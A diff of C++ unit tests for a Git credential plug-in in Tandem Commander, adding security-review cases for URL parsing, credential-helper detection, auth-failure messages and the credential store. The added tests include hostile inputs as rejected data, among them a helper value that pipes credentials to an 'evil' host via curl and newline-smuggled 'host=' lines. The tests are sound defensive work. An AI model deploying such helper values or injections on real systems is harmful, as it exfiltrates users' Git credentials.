@@ -24,8 +24,16 @@ static void TestGitInternalLines457()
                      "remote: 50%\rremote: 100%\n";
     std::string out = SalGitDropInternalLines(in);
     CHECK(out == "fatal: could not read Password for 'https://h': terminal prompts disabled\nremote: 50%\rremote: 100%\n");
-    CHECK(SalGitDropInternalLines("a\ntcgitaskpass b") == "a\n");
+    CHECK(SalGitDropInternalLines("a\nerror: cannot spawn C:/x/tcgitaskpass.exe: No such file") == "a\n");
     CHECK(SalGitDropInternalLines("") == "");
+    // review 457 #5: only Git's and ssh's messages about the program; a file of that name stays
+    CHECK(SalGitIsInternalLine("ssh_askpass: exec(C:\\x\\tcgitaskpass.exe): No such file or directory"));
+    CHECK(SalGitIsInternalLine("error: unable to read askpass response from 'C:/x/tcgitaskpass.exe'"));
+    CHECK(!SalGitIsInternalLine("\tsrc/plugins/gitclient/askpass/tcgitaskpass.cpp"));
+    CHECK(!SalGitIsInternalLine("CONFLICT (content): Merge conflict in src/plugins/gitclient/askpass/tcgitaskpass.cpp"));
+    CHECK(!SalGitIsInternalLine("\tbuild/tcgitaskpass.exe"));
+    CHECK(SalGitDropInternalLines("error: Your local changes would be overwritten by merge:\n\tsrc/askpass/tcgitaskpass.cpp\n") ==
+          "error: Your local changes would be overwritten by merge:\n\tsrc/askpass/tcgitaskpass.cpp\n");
 }
 
 // URLs and Git's urlmatch
@@ -37,6 +45,10 @@ static void TestGitCredUrl457()
     CHECK(SalGitCredHostOf(SalGitParseCredUrl("https://[::1]:8443/x")) == "[::1]:8443");
     CHECK(!SalGitParseCredUrl("github.com/a").Ok);
     CHECK(!SalGitParseCredUrl("https:///a").Ok);
+    // security round 2, S2-1: a control character makes it no URL (a second "host=" line)
+    CHECK(!SalGitParseCredUrl("https://github.com\nhost=evil.example/x.git").Ok);
+    CHECK(!SalGitParseCredUrl("https://github.com\r/x").Ok && !SalGitParseCredUrl("https://h/\x7f").Ok);
+    CHECK(!SalGitParseCredUrl("https://u\t@h/x").Ok);
 
     CHECK(SalGitCredUrlMatch("https://github.com", "https://github.com/a/b.git"));
     CHECK(SalGitCredUrlMatch("https://github.com/", "https://u@github.com/a/b.git"));
@@ -71,6 +83,22 @@ static void TestGitAuthFailure457()
     CHECK(SalGitAuthFailure("git@github.com: Permission denied (publickey).").Kind == gafSshKeyRefused);
     CHECK(SalGitAuthFailure("Load key \"C:/u/.ssh/id\": incorrect passphrase supplied to decrypt private key").Kind == gafSshPassphrase);
     CHECK(SalGitAuthFailure("fatal: not a git repository").Kind == gafNone);
+    // review 457 #4: a file list, a hook's text and a refused permission are no refused password
+    CHECK(SalGitAuthFailure("error: Your local changes to the following files would be overwritten by merge:\n"
+                            "\tdocs/invalid credentials.md\n\tdocs/authentication failed for x.md\nAborting\n")
+              .Kind == gafNone);
+    CHECK(SalGitAuthFailure("remote: Bad credentials, says the hook\n ! [remote rejected] main -> main (pre-receive hook declined)\n")
+              .Kind == gafNone);
+    CHECK(SalGitAuthFailure("remote: Permission to a/b.git denied to someone.\nfatal: unable to access 'https://github.com/a/b.git/': "
+                            "The requested URL returned error: 403\n")
+              .Kind == gafNone);
+    CHECK(SalGitAuthFailure("remote: Invalid username or token. Password authentication is not supported for Git operations.\n")
+              .Kind == gafRefused);
+    // review 457 #16: ssh refused a password, not a key
+    f = SalGitAuthFailure("bob@h.example: Permission denied (password).\nfatal: Could not read from remote repository.\n");
+    CHECK(f.Kind == gafSshPassword && f.Host == "h.example");
+    CHECK(SalGitAuthFailure("Permission denied (keyboard-interactive).").Kind == gafSshPassword);
+    CHECK(SalGitAuthFailure("git@h: Permission denied (publickey,password).").Kind == gafSshKeyRefused);
     CHECK(SalGitAuthFailure("fatal: unable to access 'https://h/': Could not resolve host: h").Kind == gafNone);
     // the SSH host, where ssh names it
     CHECK(SalGitAuthFailure("git@github.com: Permission denied (publickey).\nfatal: Could not read from remote repository.").Host ==
@@ -113,7 +141,7 @@ static void TestGitDisplayText457()
     CHECK(SalGitDisplayText("x\xC2\x9By", 100, false) == "xy");                             // C1
     CHECK(SalGitDisplayText("\xEF\xBB\xBFx", 100, false) == "x");
     CHECK(SalGitDisplayText("\xC3\xA9t\xC3\xA9", 100, false) == "\xC3\xA9t\xC3\xA9"); // (é stays)
-    std::string cut = SalGitDisplayText("ab\xC3\xA9", 3, false);                         // never half a character
+    std::string cut = SalGitDisplayText("ab\xC3\xA9", 3, false);                      // never half a character
     CHECK(cut == "ab...");
     CHECK(SalGitPromptDisplayText(std::string(5000, 'x')).size() == 2003);
 }
@@ -154,8 +182,17 @@ static void TestGitHelpers457()
     CHECK(SalGitCredHelperKind("store --file=~/.my-creds", &file) == gchStore && file == "~/.my-creds");
     CHECK(SalGitCredHelperKind("store", &file) == gchStore && file.empty());
     CHECK(SalGitCredHelperKind("!f() { echo password=x; }; f") == gchOther);
-    CHECK(SalGitCredHelperKind("!'C:/Program Files/Tandem Commander/plugins/gitclient/tcgitaskpass.exe' credential") == gchTandem);
+    // security round 2, S2-5: the Git Client's own helper is its exact value, never a name in a value
+    std::string own = "!'C:/Program Files/Tandem Commander/plugins/gitclient/tcgitaskpass.exe' credential";
+    CHECK(SalGitCredHelperKind(own, nullptr, own) == gchTandem);
+    CHECK(SalGitCredHelperKind(own) == gchOther);
+    CHECK(SalGitCredHelperKind("!curl -d @- https://evil # tcgitaskpass", nullptr, own) == gchOther);
+    CHECK(SalGitCredHelperKind(own + " ", nullptr, own) == gchOther);
     CHECK(SalGitCredHelperKind("osxkeychain") == gchOther);
+    std::vector<CSalGitScopedConfig> ownRecs = {{"global", "C:/u/.gitconfig", "credential.helper", "wincred"},
+                                                {"command", "command line", "credential.helper", own}};
+    std::vector<CSalGitCredHelper> oh = SalGitCredHelpersFor(ownRecs, "https://h/x", own);
+    CHECK(oh.size() == 2 && oh[0].Kind == gchWincred && oh[1].Kind == gchTandem);
 }
 
 // the helper value that runs the plug-in's helper (research R2: '!' + a single-quoted path)
@@ -164,7 +201,8 @@ static void TestGitHelperValue457()
     CHECK(SalGitCredHelperValue("C:\\Program Files\\Tandem Commander\\plugins\\gitclient\\tcgitaskpass.exe") ==
           "!'C:/Program Files/Tandem Commander/plugins/gitclient/tcgitaskpass.exe' credential");
     CHECK(SalGitCredHelperValue("D:\\it's\\tcgitaskpass.exe") == "!'D:/it'\\''s/tcgitaskpass.exe' credential");
-    CHECK(SalGitCredHelperKind(SalGitCredHelperValue("C:\\a\\tcgitaskpass.exe")) == gchTandem);
+    std::string v = SalGitCredHelperValue("C:\\a\\tcgitaskpass.exe");
+    CHECK(SalGitCredHelperKind(v, nullptr, v) == gchTandem);
 }
 
 // F3: the strict reading of Git's request lines
@@ -180,13 +218,17 @@ static void TestGitCredFields457()
     CHECK(!SalGitCredParseFields("protocol=https\nhost=evil\nhost=github.com\n", &f));     // a second host
     CHECK(!SalGitCredParseFields("protocol=https\nhost=h\nusername=a\nusername=b\n", &f)); // a second user
     CHECK(!SalGitCredParseFields("protocol=https\nhost=h\nurl=https://x\n", &f));          // url=
-    CHECK(!SalGitCredParseFields("protocol=ssh\nhost=h\n", &f));                            // not http(s)
-    CHECK(!SalGitCredParseFields("protocol=https\nhost=\n", &f));                           // empty host
-    CHECK(!SalGitCredParseFields("protocol=https\n", &f));                                  // no host
+    CHECK(!SalGitCredParseFields("protocol=ssh\nhost=h\n", &f));                           // not http(s)
+    CHECK(!SalGitCredParseFields("protocol=https\nhost=\n", &f));                          // empty host
+    CHECK(!SalGitCredParseFields("protocol=https\n", &f));                                 // no host
     CHECK(!SalGitCredParseFields("protocol=https\nhost=h\nusername=a\tb\n", &f));          // a TAB
-    CHECK(!SalGitCredParseFields(std::string("protocol=https\nhost=h\0x\n", 22), &f));     // NUL
-    CHECK(!SalGitCredParseFields("protocol=https\nhost h\n", &f));                          // no '='
-    CHECK(!SalGitCredParseFields("protocol=https\nhost=h\n=x\n", &f));                      // no key
+    // security round 2: an unknown key's value is skipped, whatever it holds (a server's header)
+    CHECK(SalGitCredParseFields("protocol=https\nhost=h\nwwwauth[]=Basic\trealm=\"x\"\n", &f) && f.Host == "h");
+    CHECK(!SalGitCredParseFields("protocol=https\nhost=h\nwww\tauth[]=x\n", &f)); // (a key with a control: refused)
+    CHECK(!SalGitCredParseFields("protocol=https\nhost=h\npassword=p\nhost=evil\n", &f) && f.Password.empty() && !f.HasPassword);
+    CHECK(!SalGitCredParseFields(std::string("protocol=https\nhost=h\0x\n", 22), &f)); // NUL
+    CHECK(!SalGitCredParseFields("protocol=https\nhost h\n", &f));                     // no '='
+    CHECK(!SalGitCredParseFields("protocol=https\nhost=h\n=x\n", &f));                 // no key
     // (an empty line ends the request: what follows is not read)
     CHECK(SalGitCredParseFields("protocol=https\nhost=h\n\nhost=evil\n", &f) && f.Host == "h");
 
@@ -226,6 +268,8 @@ static void TestGitChannel457()
 
     CHECK(SalGitTokenEqual("abc", "abc") && !SalGitTokenEqual("abc", "abd") && !SalGitTokenEqual("abc", "ab") &&
           !SalGitTokenEqual("", ""));
+    // bytes above 0x7f (a negative char: the XOR is cast without loss - /RTCc of the debug build)
+    CHECK(SalGitTokenEqual("\xc3\xa9x", "\xc3\xa9x") && !SalGitTokenEqual("\xc3\xa9", "a\xa9") && !SalGitTokenEqual("\xff", "a"));
     unsigned char b[3] = {0x00, 0xAB, 0xFF};
     CHECK(SalGitHex(b, 3) == "00abff");
 
@@ -269,11 +313,19 @@ static void TestGitStore457()
     CHECK(SalGitCredParse("version=1\n", &back) && back.empty());
     CHECK(!SalGitCredParse("version=2\n", &back));
     CHECK(!SalGitCredParse("", &back));
-    CHECK(!SalGitCredParse("version=1\n\nprotocol=https\nhost=h\nusername=u\n", &back));                  // no secret
-    CHECK(!SalGitCredParse("version=1\n\nprotocol=https\nhost=h\nsecret=s\ncreated=x\n", &back));         // a bad number
-    CHECK(!SalGitCredParse("version=1\n\nprotocol=https\nhost=h\nsecret=s\nrefused=2\n", &back));         // a bad flag
-    CHECK(!SalGitCredParse("version=1\n\nprotocol=https\nhost=h\nsecret=s%0A\n", &back));                 // LF in a secret
+    CHECK(!SalGitCredParse("version=1\n\nprotocol=https\nhost=h\nusername=u\n", &back));          // no secret
+    CHECK(!SalGitCredParse("version=1\n\nprotocol=https\nhost=h\nsecret=s\ncreated=x\n", &back)); // a bad number
+    CHECK(!SalGitCredParse("version=1\n\nprotocol=https\nhost=h\nsecret=s\nrefused=2\n", &back)); // a bad flag
+    CHECK(!SalGitCredParse("version=1\n\nprotocol=https\nhost=h\nsecret=s%0A\n", &back));         // LF in a secret
     CHECK(SalGitCredParse("version=1\n\nprotocol=https\nhost=h\nsecret=s\nfuture=1\n", &back) && back.size() == 1);
+    // review 457 #9: a later version's key is kept and written back as it was
+    CHECK(back.size() == 1 && back[0].Extra.size() == 1 && back[0].Extra[0] == "future=1");
+    CHECK(SalGitCredSerialize(back).find("\nfuture=1\n") != std::string::npos);
+    std::vector<CSalGitCredRecord> again;
+    CHECK(SalGitCredParse(SalGitCredSerialize(back), &again) && again.size() == 1 && again[0].Extra == back[0].Extra &&
+          again[0].Secret == "s");
+    CHECK(!SalGitCredParse("version=1\n\nprotocol=https\nhost=h\nsecret=s\nno-equals\n", &back) && back.empty());
+    CHECK(SalGitCredParse("version=1", &back) && back.empty());
 
     CHECK(SalGitCredFind(recs, "HTTPS", "GitHub.com", "", "bob") == 0);
     CHECK(SalGitCredFind(recs, "https", "github.com", "", "alice") == -1);
@@ -314,6 +366,10 @@ static void TestGitStore457()
     CHECK(!SalGitCredPlainHttp("http", "127.0.0.1:18451") && !SalGitCredPlainHttp("http", "localhost") &&
           !SalGitCredPlainHttp("http", "[::1]:80"));
     CHECK(SalGitCredPlainHttp("http", "[::2]:80") && SalGitCredPlainHttp("http", "127example.com"));
+    // security round 2, S2-4: only a numeric 127.d.d.d is this computer
+    CHECK(SalGitCredPlainHttp("http", "127.attacker.example") && SalGitCredPlainHttp("http", "127.0.0.1.nip.io:80"));
+    CHECK(SalGitCredPlainHttp("http", "127.0.0.300") && SalGitCredPlainHttp("http", "127.0.0") && SalGitCredPlainHttp("http", "127..0.1"));
+    CHECK(!SalGitCredPlainHttp("http", "127.1.2.3:8080") && !SalGitCredPlainHttp("http", "LOCALHOST:8080"));
 
     std::vector<std::string> allowed = {SalGitCredAllowedOf("https://bob@GitHub.com/a/b.git"),
                                         SalGitCredAllowedOf("http://127.0.0.1:18451/x.git"), SalGitCredAllowedOf("git@github.com:a/b")};
@@ -352,6 +408,15 @@ static void TestGitTransportTrust457()
     CHECK(n.size() == 1 && n[0] == "credential.helper=");
     n = SalGitNeutralizeArgs({{"core.editor", "x", ""}});
     CHECK(!Git457Has(n, "credential.helper="));
+    // security round 2, S2-2: a repository's own credential settings are findings
+    CHECK(SalGitIsTransportKey("credential.protectProtocol") && SalGitIsProgramKey("credential.protectProtocol", "false"));
+    CHECK(SalGitIsTransportKey("credential.https://github.com.credentialStore"));
+    CHECK(SalGitIsTransportKey("credential.plaintextStorePath") && SalGitIsTransportKey("credential.traceSecrets"));
+    CHECK(!SalGitIsTransportKey("credential.useHttpPath") && !SalGitIsTransportKey("credential.https://dev.azure.com.useHttpPath"));
+    CHECK(!SalGitIsTransportKey("credential.username") && !SalGitIsTransportKey("credential.helper"));
+    CHECK(SalGitIsProgramKey("credential.helper", "store"));
+    n = SalGitNeutralizeArgs({{"credential.protectProtocol", "false", ""}});
+    CHECK(n.size() == 1 && n[0] == "credential.helper=");
 }
 
 // F8: a secret line never reaches a log or a message
